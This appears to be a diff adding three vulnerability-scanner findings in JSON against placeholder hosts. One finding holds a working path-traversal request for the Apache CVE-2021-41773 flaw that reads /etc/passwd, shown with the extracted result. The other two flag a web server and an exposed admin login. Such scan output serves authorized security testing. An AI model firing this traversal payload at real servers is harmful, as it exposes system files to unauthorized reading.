@@ -1,0 +1,3 @@
+{"template-id":"CVE-2021-41773","info":{"name":"Apache 2.4.49 Path Traversal","severity":"high"},"host":"https://in-scope.example.com","matched-at":"https://in-scope.example.com/cgi-bin/.%2e/.%2e/etc/passwd","matcher-name":"path-traversal","extracted-results":["root:x:0:0:root:/root:/bin/bash"]}
+{"template-id":"tech-detect","info":{"name":"Nginx Detect","severity":"info"},"host":"https://in-scope.example.com","matched-at":"https://in-scope.example.com/","matcher-name":"server"}
+{"template-id":"exposed-panel","info":{"name":"Admin Panel Exposed","severity":"medium"},"host":"https://admin.example.com","matched-at":"https://admin.example.com/login","matcher-name":"body"}
